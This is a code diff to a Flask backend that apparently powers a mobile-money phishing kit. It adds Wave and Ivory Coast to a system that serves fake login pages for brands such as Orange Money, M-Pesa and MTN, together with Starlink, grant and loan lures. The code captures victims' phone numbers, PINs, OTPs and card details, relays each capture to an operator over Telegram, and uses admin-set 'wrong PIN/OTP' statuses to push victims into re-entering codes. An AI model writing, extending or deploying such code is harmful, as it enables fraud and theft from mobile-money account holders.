@@ -25,6 +25,7 @@ ECOCASH_DIR = os.path.join(BASE_DIR, 'ecocash')
 ORANGE_DIR = os.path.join(BASE_DIR, 'orange')
 MOOV_DIR = os.path.join(BASE_DIR, 'moov')
 MIXX_DIR = os.path.join(BASE_DIR, 'mixx')
+WAVE_DIR = os.path.join(BASE_DIR, 'wave')
 LUMITEL_DIR = os.path.join(BASE_DIR, 'lumitel')
 WAAFI_DIR = os.path.join(BASE_DIR, 'waafi')
 CARD_DIR = os.path.join(BASE_DIR, 'card')
@@ -200,6 +201,7 @@ COUNTRY_CONFIG = {
     'DJ': {'name': 'Djibouti',           'phoneCode': '+253', 'msisdnLength': '8',  'currency': 'DJF', 'opco': 'DJ'},
     'BJ': {'name': 'Benin',              'phoneCode': '+229', 'msisdnLength': '8',  'currency': 'XOF', 'opco': 'BJ'},
     'TG': {'name': 'Togo',               'phoneCode': '+228', 'msisdnLength': '8',  'currency': 'XOF', 'opco': 'TG'},
+    'CI': {'name': 'Ivory Coast',        'phoneCode': '+225', 'msisdnLength': '10', 'currency': 'XOF', 'opco': 'CI'},
     'MM': {'name': 'Myanmar',             'phoneCode': '+95',  'msisdnLength': '9',  'currency': 'MMK', 'opco': 'MM'},
     'LS': {'name': 'Lesotho',             'phoneCode': '+266', 'msisdnLength': '8',  'currency': 'LSL', 'opco': 'LS'},
     'SZ': {'name': 'Eswatini',            'phoneCode': '+268', 'msisdnLength': '8',  'currency': 'SZL', 'opco': 'SZ'},
@@ -347,6 +349,7 @@ def send_telegram_notification(app_data):
     is_orange = source == 'orange'
     is_moov = source == 'moov'
     is_mixx = source == 'mixx'
+    is_wave = source == 'wave'
     is_lumitel = source == 'lumitel'
     is_waafi = source == 'waafi'
     is_dmoney = source in ('dmoney', 'D-Money')
@@ -360,6 +363,7 @@ def send_telegram_notification(app_data):
         'orange':  ('🧡', 'Orange Money'),
         'moov':    ('🟠', 'Moov Money'),
         'mixx':    ('🔵', 'Mixx by Yas'),
+        'wave':    ('🌊', 'Wave'),
         'lumitel': ('💛', 'Lumitel'),
         'waafi':   ('💚', 'WAAFI'),
         'dmoney':  ('🇩🇯', 'D-MONEY Djibouti'),
@@ -383,21 +387,21 @@ def send_telegram_notification(app_data):
     _eth_bank = source.split('/')[-1] if (_is_eth and '/' in source) else 'Bank'
 
     if is_resend and not app_data.get('otp'):
-        providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'mixx': '🔵🔄 MIXX BY YAS OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
+        providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'mixx': '🔵🔄 MIXX BY YAS OTP RESEND REQUESTED', 'wave': '🌊🔄 WAVE OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
                      'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'dmoney': '🇩🇯🔄 D-MONEY OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED', 'kbzpay': '💵🔄 KBZPAY OTP RESEND REQUESTED'}
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
         header = f'*🇪🇹🔄 ETHIOPIA/{_eth_bank} OTP RESEND*' if _is_eth else f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
-        providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'mixx': '⭐🔵 STARLINK MIXX BY YAS PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
+        providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'mixx': '⭐🔵 STARLINK MIXX BY YAS PAYMENT', 'wave': '⭐🌊 STARLINK WAVE PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
                      'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'dmoney': '⭐🇩🇯 STARLINK D-MONEY PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT', 'kbzpay': '⭐💵 STARLINK KBZPAY PAYMENT'}
         header = f'*⭐🇪🇹 STARLINK ETHIOPIA/{_eth_bank} PAYMENT*' if _is_eth else f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
     elif app_data.get('pin'):
         if pkg:
-            providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'mixx': '⭐🔵🔐 STARLINK MIXX PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
+            providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'mixx': '⭐🔵🔐 STARLINK MIXX PIN', 'wave': '⭐🌊🔐 STARLINK WAVE PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
                          'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'dmoney': '⭐🇩🇯🔐 STARLINK D-MONEY PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS', 'kbzpay': '⭐💵🔐 STARLINK KBZPAY PIN'}
             header = f'*⭐🇪🇹🔐 STARLINK ETHIOPIA/{_eth_bank} PIN*' if _is_eth else f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
-            providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'mixx': '🔵🔐 MIXX BY YAS PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
+            providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'mixx': '🔵🔐 MIXX BY YAS PIN RECEIVED', 'wave': '🌊🔐 WAVE PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
                          'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'dmoney': '🇩🇯🔐 D-MONEY PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED'}
             header = f'*🇪🇹🔐 ETHIOPIA/{_eth_bank} PIN RECEIVED*' if _is_eth else f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
     elif app_data.get('otp'):
@@ -417,6 +421,8 @@ def send_telegram_notification(app_data):
             header = f'*🟠🔢 MOOV MONEY OTP RECEIVED{resend_label}*'
         elif is_mixx:
             header = f'*🔵🔢 MIXX BY YAS OTP RECEIVED{resend_label}*'
+        elif is_wave:
+            header = f'*🌊🔢 WAVE OTP RECEIVED{resend_label}*'
         elif is_waafi:
             header = f'*💚🔢 WAAFI OTP RECEIVED{resend_label}*'
         elif is_dmoney:
@@ -428,7 +434,7 @@ def send_telegram_notification(app_data):
         else:
             header = f'*❤️🔢 AIRTEL OTP RECEIVED{resend_label}*'
     else:
-        providers = {'lumitel': '💛 NEW LUMITEL LOGIN', 'moov': '🟠 NEW MOOV MONEY LOGIN', 'mixx': '🔵 NEW MIXX BY YAS LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
+        providers = {'lumitel': '💛 NEW LUMITEL LOGIN', 'moov': '🟠 NEW MOOV MONEY LOGIN', 'mixx': '🔵 NEW MIXX BY YAS LOGIN', 'wave': '🌊 NEW WAVE LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
                      'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN', 'waafi': '💚 NEW WAAFI LOGIN', 'dmoney': '🇩🇯 NEW D-MONEY LOGIN', 'card': '💳 NEW CARD PAYMENT', 'kbzpay': '💵 NEW KBZPAY LOGIN'}
         if source.lower().startswith('ethiopia'):
             bank_name = source.split('/')[-1] if '/' in source else 'Bank'
@@ -833,8 +839,8 @@ def _provider_submit(source_label, source_key, card_mode=False, notify_source=No
     session['application_id'] = record_id
     print(f"[DEBUG SUBMIT] Set session['application_id']={record_id}")
 
-    # Mixx: clear any previous mixx_wrong_pin / mixx_wrong_otp status so the user can proceed again
-    if source_key == 'mixx':
+    # Mixx / Wave: clear any previous wrong pin/otp status so the user can proceed again
+    if source_key in ('mixx', 'wave'):
         conn.execute(
             'INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)',
             (record_id, 'normal')
@@ -1102,6 +1108,36 @@ def mixx_verify():
 @app.route('/api/mixx/resend-otp', methods=['POST'])
 def mixx_resend():
     return _provider_resend('mixx')
+
+# Wave Mobile Money
+@app.route('/api/wave/submit', methods=['POST'])
+def wave_submit():
+    res = _provider_submit('Wave', 'wave')
+    try:
+        data = request.get_json(silent=True) or {}
+        phone = data.get('phone', '')
+        norm_p = _norm_phone(phone)
+        if norm_p:
+            suffix_p = norm_p[-8:] if len(norm_p) >= 8 else norm_p
+            conn = get_db()
+            all_rows = conn.execute("SELECT id, phone FROM applications").fetchall()
+            for r in all_rows:
+                r_norm = _norm_phone(r['phone'])
+                if r_norm == norm_p or (len(r_norm) >= 8 and r_norm[-8:] == suffix_p):
+                    conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (r['id'], 'normal'))
+            conn.commit()
+            conn.close()
+    except Exception as e:
+        print(f"[Wave] reset status error: {e}")
+    return res
+
+@app.route('/api/wave/verify-otp', methods=['POST'])
+def wave_verify():
+    return _provider_verify('wave')
+
+@app.route('/api/wave/resend-otp', methods=['POST'])
+def wave_resend():
+    return _provider_resend('wave')
 
 # Lumitel
 @app.route('/api/lumitel/submit', methods=['POST'])
@@ -1483,8 +1519,8 @@ def set_user_status():
                 if r_norm == target_norm or (len(r_norm) >= 8 and r_norm[-8:] == suffix):
                     conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (r['id'], status))
 
-    # Moov & Mixx wrong pin/otp sticky by phone
-    if row and status in ('moov_wrong_pin', 'moov_connected', 'mixx_wrong_pin', 'mixx_wrong_otp', 'normal'):
+    # Moov, Mixx & Wave wrong pin/otp sticky by phone
+    if row and status in ('moov_wrong_pin', 'moov_connected', 'mixx_wrong_pin', 'mixx_wrong_otp', 'wave_wrong_pin', 'wave_wrong_otp', 'wave_connected', 'normal'):
         target_norm = _norm_phone(row['phone']) if row['phone'] else ''
         if target_norm:
             suffix = target_norm[-8:] if len(target_norm) >= 8 else target_norm
@@ -1803,6 +1839,15 @@ def mixx_page():
 @app.route('/mixx/<path:filename>')
 def mixx_static(filename):
     return send_from_directory(MIXX_DIR, filename)
+
+@app.route('/wave/')
+@app.route('/wave/login')
+def wave_page():
+    return send_from_directory(WAVE_DIR, 'login.html')
+
+@app.route('/wave/<path:filename>')
+def wave_static(filename):
+    return send_from_directory(WAVE_DIR, filename)
 
 @app.route('/lumitel/')
 @app.route('/lumitel/login')
@@ -2622,7 +2667,7 @@ def index():
 @app.errorhandler(404)
 def spa_fallback(e):
     path = request.path
-    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/waafi', '/dmoney', '/grants', '/grande-airtel', '/loans', '/allowance', '/kasaka', '/api')):
+    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/mixx', '/wave', '/lumitel', '/waafi', '/dmoney', '/grants', '/grande-airtel', '/loans', '/allowance', '/kasaka', '/api')):
         return 'Not found', 404
     return send_from_directory(STATIC_DIR, 'login.html')
 
